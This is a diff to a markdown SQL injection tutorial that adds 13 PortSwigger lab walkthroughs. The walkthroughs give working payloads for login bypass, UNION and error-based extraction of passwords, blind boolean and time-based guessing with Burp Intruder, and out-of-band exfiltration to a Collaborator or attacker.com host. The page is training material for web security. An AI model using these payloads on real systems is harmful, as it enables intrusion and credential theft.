@@ -4,7 +4,28 @@
 
 > **In plain words:** Text typed into a page changes the question the site asks its database.
 
-**On this page:** [What it is](#what-it-is) · [A first example](#a-first-example) · [Types at a glance](#types-at-a-glance) · [1. In-band SQLi](#1-in-band-sqli) · [2. Blind SQLi](#2-blind-sqli) · [3. Out-of-band SQLi](#3-out-of-band-sqli) · [Mitigation](#mitigation)
+A website asks its database questions all day long. "Show me the gifts." "Is this password right?" SQL injection is what happens when you're allowed to finish the question. Ready to put words in its mouth?
+
+**On this page:** [What it is](#what-it-is) · [Impact](#impact) · [A first example](#a-first-example) · [Types at a glance](#types-at-a-glance) · [Labs: in-band SQL injection](#labs-in-band-sql-injection) · [Labs: blind SQL injection](#labs-blind-sql-injection) · [Labs: out-of-band SQL injection](#labs-out-of-band-sql-injection) · [Mitigation](#mitigation)
+
+<details>
+<summary><b>Jump to a lab (13)</b></summary>
+
+1. [Hidden data in a WHERE clause](#lab-hidden-data-in-a-where-clause)
+2. [Login bypass](#lab-login-bypass)
+3. [Find the number of columns](#lab-find-the-number-of-columns)
+4. [Find a column that accepts text](#lab-find-a-column-that-accepts-text)
+5. [Read data from another table](#lab-read-data-from-another-table)
+6. [Several values in one column](#lab-several-values-in-one-column)
+7. [Visible error-based SQL injection](#lab-visible-error-based-sql-injection)
+8. [Conditional responses](#lab-conditional-responses)
+9. [Conditional errors](#lab-conditional-errors)
+10. [Time delays](#lab-time-delays)
+11. [Time delays and data](#lab-time-delays-and-data)
+12. [Out-of-band interaction](#lab-out-of-band-interaction)
+13. [Out-of-band data theft](#lab-out-of-band-data-theft)
+
+</details>
 
 ## What it is
 
@@ -13,6 +34,14 @@ SQL injection (SQLi) lets an attacker change the queries an application sends to
 1. Passwords
 2. Credit card details
 3. Personal information
+
+## Impact
+
+- Private data is read: passwords, cards, personal details.
+- Data is changed or deleted.
+- Logins are bypassed.
+- In the worst case, the attacker controls the server.
+- The company faces fines and loses trust.
 
 ## A first example
 
@@ -42,76 +71,119 @@ As a result, unreleased products appear too.
 | Blind | Through small differences or delays |
 | Out-of-band | Through another channel, such as DNS |
 
-## 1. In-band SQLi
+## Labs: in-band SQL injection
 
-### Error-based
+The answer appears directly on the page.
 
-The attacker makes the database show an error that contains data.
+### Lab: Hidden data in a WHERE clause
 
-**Lab: visible error-based SQL injection** ([PortSwigger](https://portswigger.net/web-security/sql-injection/blind/lab-sql-injection-visible-error-based))
+**Goal:** Show products that are not released yet.
 
-1. Click a product, find the `TrackingId` cookie in Burp and add a single quote. An error appears.
-2. Try a cast. The error says the condition must be a boolean:
+**Method:** `OR 1=1` is always true, and `--` cuts off the rest of the query.
 
-```sql
-TrackingId=ogAZZfxtOKUELbuJ' AND CAST((SELECT 1) AS int)--
-```
+**Steps**
 
-3. Turn it into a comparison and ask for usernames. The error now complains about multiple rows or too little space:
+1. Click a product category and find `category=` in the URL.
+2. Change it to:
 
 ```sql
-TrackingId=ogAZZfxtOKUELbuJ' AND 1=CAST((SELECT username FROM users) AS int)--
+'+OR+1=1--
 ```
 
-4. Remove the original ID to save space and limit the result to one row. The error shows the admin username:
+3. More products appear, including unreleased ones.
+
+### Lab: Login bypass
+
+**Goal:** Log in as `administrator` without a password.
+
+**Method:** The comment marker removes the password check from the query.
+
+**Steps**
+
+1. Open the login page.
+2. Enter this username and any password:
 
 ```sql
-TrackingId=' AND 1=CAST((SELECT username FROM users LIMIT 1) AS int)--
+administrator'--
 ```
 
-5. Ask for the password in the same way:
+3. You are logged in.
 
-```sql
-TrackingId=' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--
-```
+### Lab: Find the number of columns
 
-### UNION-based
+**Goal:** Learn how many columns the original query returns.
 
-`UNION` joins the attacker's results to the original results:
+**Method:** `UNION` only works when both queries have the same number of columns.
 
-```sql
-SELECT a, b FROM table1 UNION SELECT c, d FROM table2
-```
+**Steps**
 
-Both queries need the same number of columns, with compatible data types.
-
-1. **Find the number of columns.** Add `NULL` values until the error disappears, or raise the `ORDER BY` number until an error appears:
+1. Add one `NULL` to the category value:
 
 ```sql
 '+UNION+SELECT+NULL--
-'+UNION+SELECT+NULL,NULL--
-' ORDER BY 1--
-' ORDER BY 2--
 ```
 
-2. **Find a text column.** Move a test word through each position. An error means that column does not accept text:
+2. An error appears. Add another `NULL`:
+
+```sql
+'+UNION+SELECT+NULL,NULL--
+```
+
+3. Continue until the error disappears. Count the `NULL` values.
+
+**Another way:** use `' ORDER BY 1--`, `' ORDER BY 2--` and so on. The last number without an error is the answer.
+
+### Lab: Find a column that accepts text
+
+**Goal:** Find where your text can appear.
+
+**Method:** Text in a number column causes an error, so test one position at a time.
+
+**Steps**
+
+1. Find the number of columns first.
+2. Put the word given by the lab in each position:
 
 ```sql
 '+UNION+SELECT+'abcdef',NULL,NULL--
 '+UNION+SELECT+NULL,'abcdef',NULL--
 ```
 
-3. **Read the data:**
+3. When there is no error and the word appears, you've found it.
+
+### Lab: Read data from another table
+
+**Goal:** Get the administrator's password.
+
+**Method:** Ask for the `users` table in the second half of the `UNION`.
+
+**Steps**
+
+1. Confirm that there are two text columns.
+2. Send:
 
 ```sql
-' UNION SELECT username, password FROM users--
+'+UNION+SELECT+username,+password+FROM+users--
 ```
 
-4. **If only one column accepts text,** join the values:
+3. Find the administrator's password on the page and log in.
+
+### Lab: Several values in one column
+
+**Goal:** Read usernames and passwords with only one text column.
+
+**Method:** Join both values with a separator.
+
+**Steps**
+
+1. Confirm that only the second column accepts text.
+2. Send:
 
 ```sql
-' UNION SELECT username || '~' || password FROM users--
+'+UNION+SELECT+NULL,username||'~'||password+FROM+users--
 ```
+
+3. Split each result at `~` and log in as the administrator.
 
 **Database differences**
 
@@ -119,73 +191,208 @@ Both queries need the same number of columns, with compatible data types.
 - **MySQL** needs a space after `--`, or use `#`.
 - More in the [SQL injection cheat sheet](https://portswigger.net/web-security/sql-injection/cheat-sheet).
 
-## 2. Blind SQLi
+### Lab: Visible error-based SQL injection
 
-The page shows neither the results nor the errors, so the attacker asks yes-or-no questions.
+**Goal:** Make an error message tell you the password.
 
-### Boolean-based
+**Method:** Ask the database to turn text into a number. It refuses and quotes the text in the error.
 
-In this lab, a "Welcome back" message appears only when the condition is true.
+**Steps**
 
-1. Confirm a true condition: `TrackingId=xyz' AND '1'='1`
-2. Confirm a false condition: `TrackingId=xyz' AND '1'='2`
-3. Check that the `users` table exists:
+1. Find the `TrackingId` cookie in Burp and add a single quote. An error shows the query.
+2. Add `--` to repair it. Then try a cast:
+
+```sql
+TrackingId=ogAZZfxtOKUELbuJ' AND CAST((SELECT 1) AS int)--
+```
+
+3. The error asks for a boolean, so make it a comparison:
+
+```sql
+TrackingId=ogAZZfxtOKUELbuJ' AND 1=CAST((SELECT username FROM users) AS int)--
+```
+
+4. The query is now cut off because it is too long. Remove the original ID and ask for one row:
+
+```sql
+TrackingId=' AND 1=CAST((SELECT username FROM users LIMIT 1) AS int)--
+```
+
+5. The error shows `administrator`. Ask for the password:
+
+```sql
+TrackingId=' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--
+```
+
+6. Log in with it.
+
+## Labs: blind SQL injection
+
+The page won't show you the answer, but it can still nod or shake its head. You ask yes-or-no questions.
+
+### Lab: Conditional responses
+
+**Goal:** Find the administrator's password, one letter at a time.
+
+**Method:** "Welcome back" appears only when your condition is true.
+
+**Steps**
+
+1. Check that you can control the message. The first shows it, the second doesn't:
+
+```sql
+TrackingId=xyz' AND '1'='1
+TrackingId=xyz' AND '1'='2
+```
+
+2. Check that the table and the user exist:
 
 ```sql
 TrackingId=xyz' AND (SELECT 'a' FROM users LIMIT 1)='a
-```
-
-4. Check that the administrator exists:
-
-```sql
 TrackingId=xyz' AND (SELECT 'a' FROM users WHERE username='administrator')='a
 ```
 
-5. Find the password length by raising the number:
+3. Find the length. Raise the number until the message disappears. In this lab, it is 20:
 
 ```sql
 TrackingId=xyz' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1)='a
 ```
 
-6. Find each character by changing the position and the letter:
+4. Send this to Intruder. Mark the position number and the last letter:
 
 ```sql
 TrackingId=xyz' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='a
-TrackingId=xyz' AND (SELECT SUBSTRING(password,2,1) FROM users WHERE username='administrator')='a
 ```
 
-### Time-based
+5. Use a **Cluster bomb** attack with 1 to 20, and a to z plus 0 to 9.
+6. Add a **Grep - Match** rule for `Welcome back`. Put the matching letters in order and log in.
 
-The query tells the database to wait. A slow reply means "true". It works without any visible change, but it is slow.
+### Lab: Conditional errors
+
+**Goal:** Do the same when the page never changes.
+
+**Method:** Cause a division by zero only when your guess is right. An error means "yes". This lab uses Oracle.
+
+**Steps**
+
+1. Add one quote. An error appears. Add two quotes and it disappears.
+2. Confirm Oracle:
 
 ```sql
-' AND SLEEP(10)-- -
-' OR SLEEP(9)-- -
+TrackingId=xyz'||(SELECT '' FROM dual)||'
 ```
+
+3. Test the trick. The first causes an error, the second doesn't:
+
+```sql
+TrackingId=xyz'||(SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'
+TrackingId=xyz'||(SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'
+```
+
+4. In Intruder, mark the position and the letter:
+
+```sql
+TrackingId=xyz'||(SELECT CASE WHEN SUBSTR(password,1,1)='a' THEN TO_CHAR(1/0) ELSE '' END FROM users WHERE username='administrator')||'
+```
+
+5. A 500 reply means the letter is right. Collect all 20 and log in.
+
+### Lab: Time delays
+
+**Goal:** Make the database wait 10 seconds.
+
+**Method:** If you can make it sleep, your code is running.
+
+**Steps**
+
+1. Find the `TrackingId` cookie.
+2. Change it to:
+
+```sql
+TrackingId=x'||pg_sleep(10)--
+```
+
+3. The reply takes 10 seconds. That's your proof.
+
+For MySQL, use `' AND SLEEP(10)-- -`.
 
 > `OR SLEEP()` can run once for every row and may overload the database. Prefer `AND`.
 
-## 3. Out-of-band SQLi
+### Lab: Time delays and data
 
-The database sends the answer to a server that the attacker controls.
+**Goal:** Read the password with a stopwatch.
 
-### Over DNS (SQL Server)
+**Method:** Wait only when the guess is right. A slow reply means "yes".
 
-The data becomes part of a domain name that the database looks up. This is the idea in simplified form, not a ready-to-run command:
+**Steps**
+
+1. Test the idea. This one is slow, and `1=2` is fast:
+
+```sql
+TrackingId=x'%3BSELECT+CASE+WHEN+(1=1)+THEN+pg_sleep(10)+ELSE+pg_sleep(0)+END--
+```
+
+2. In Intruder, mark the position and the letter:
+
+```sql
+TrackingId=x'%3BSELECT+CASE+WHEN+(username='administrator'+AND+SUBSTRING(password,1,1)='a')+THEN+pg_sleep(10)+ELSE+pg_sleep(0)+END+FROM+users--
+```
+
+3. Send 1 request at a time, so the delays don't mix.
+4. Sort by **Response received**. The slow replies are the right letters.
+5. Put them in order and log in.
+
+## Labs: out-of-band SQL injection
+
+Here the database phones you with the answer. You need Burp Collaborator. Both labs use Oracle.
+
+### Lab: Out-of-band interaction
+
+**Goal:** Make the database contact your server.
+
+**Method:** An XML feature in Oracle looks up an external address.
+
+**Steps**
+
+1. Put this in the `TrackingId` cookie:
+
+```sql
+TrackingId=x'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//YOUR-COLLABORATOR/">+%25remote%3b]>'),'/l')+FROM+dual--
+```
+
+2. Send it and open the **Collaborator** tab.
+3. Click **Poll now**. A DNS lookup proves the flaw.
+
+### Lab: Out-of-band data theft
+
+**Goal:** Receive the password at your server.
+
+**Method:** Place the password in front of your domain name. The lookup carries it to you.
+
+**Steps**
+
+1. Send:
+
+```sql
+TrackingId=x'+UNION+SELECT+EXTRACTVALUE(xmltype('<%3fxml+version%3d"1.0"+encoding%3d"UTF-8"%3f><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http%3a//'||(SELECT+password+FROM+users+WHERE+username%3d'administrator')||'.YOUR-COLLABORATOR/">+%25remote%3b]>'),'/l')+FROM+dual--
+```
+
+2. Open **Collaborator** and poll. The password is the first part of the domain name.
+3. Log in as the administrator.
+
+### Other databases
+
+On SQL Server, the same idea uses a DNS lookup. This is simplified, not ready to run:
 
 ```sql
 '; exec xp_cmdshell('nslookup <DATA>.attacker.com') --
 ```
 
-If the database is called `testdb`, the attacker's DNS server sees a lookup for `testdb.attacker.com`.
-
-### Over HTTP (Oracle)
+If the database is called `testdb`, your server sees `testdb.attacker.com`. Oracle can also use HTTP:
 
 ```sql
 '; SELECT UTL_HTTP.REQUEST('http://attacker.com/?data=' || (SELECT user FROM dual)) FROM dual; --
 ```
-
-The attacker's web server receives the database user name in the URL.
 
 ## Mitigation
 
